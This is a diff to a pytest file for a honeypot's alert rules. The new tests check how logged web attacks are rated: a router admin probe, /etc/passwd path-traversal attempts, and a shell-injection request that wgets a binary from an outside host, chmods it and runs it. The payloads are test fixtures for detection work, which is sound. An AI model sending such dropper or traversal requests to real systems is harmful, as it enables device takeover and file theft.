@@ -32,7 +32,7 @@ def add(con, minutes_ago, service="SSH", action="login attempt", src="203.0.113.
 def test_every_rule_loads_with_a_uuid_and_a_known_level():
     rules = e.load_rules()
     titles = {r["title"] for r in rules}
-    assert len(rules) == 11 and "SSH or Telnet password guessing" in titles
+    assert len(rules) == 13 and "SSH or Telnet password guessing" in titles
     assert "Login attempt on the fake SSH or Telnet service" not in titles  # used by a correlation, not an alert itself
     assert all(r["level"] in e.LEVELS for r in rules)
 
@@ -197,3 +197,31 @@ def test_a_bug_in_the_engine_is_logged_and_the_next_run_still_happens(monkeypatc
     with pytest.raises(KeyboardInterrupt):
         e.main()
     assert len(calls) == 2 and "rule bug" in capsys.readouterr().err
+
+
+def web(con, path, minutes_ago=10, src="203.0.113.x"):
+    ts = (NOW - timedelta(minutes=minutes_ago)).strftime(e.FMT)
+    con.execute("INSERT INTO events (ts, service, port, action, technique, country, src, src_hash, detail) VALUES (?,?,?,?,?,?,?,?,?)",
+                (ts, "HTTP", 80, "request", "T1190 Exploit Public-Facing Application", "CN", src, "h", json.dumps({"path": path})))
+
+
+def test_a_single_router_probe_is_medium_repeated_exploits_are_high_and_a_dropper_is_high_even_once(db):
+    """The AI analyst rated single /boaform/ probes Low while the rule said High: one probe is commodity scanning."""
+    con = e.connect(db)
+    web(con, "/boaform/admin/formLogin", src="198.51.100.x")                                   # one probe
+    for i in range(3):
+        web(con, f"/cgi-bin/../../etc/passwd{i}", src="192.0.2.x")                              # three attempts in an hour
+    web(con, "/shell?cd+/tmp;wget+http://203.0.113.9/x+-O+.x;chmod+777+.x", src="203.0.113.x")  # one request, but a botnet dropper
+    e.tick(con, e.load_rules(), NOW)
+    got = {r["src"]: (r["severity"], r["title"].split(" from ")[0]) for r in con.execute("SELECT src, severity, title FROM incidents")}
+    assert got["198.51.100.x"] == ("Medium", "Web exploit attempt")
+    assert got["192.0.2.x"][0] == "High" and got["203.0.113.x"] == ("High", "Web request tries to download or run code")
+
+
+def test_a_changed_rule_level_reaches_alerts_that_already_exist(db):
+    con = e.connect(db)
+    web(con, "/boaform/admin/formLogin")
+    e.tick(con, e.load_rules(), NOW)
+    con.execute("UPDATE alerts SET level = 'high', rule_title = 'old name'")                    # as stored by an earlier version of the rule
+    e.tick(con, e.load_rules(), NOW + timedelta(minutes=1))
+    assert con.execute("SELECT level, rule_title FROM alerts").fetchone()[:] == ("medium", "Web exploit attempt")
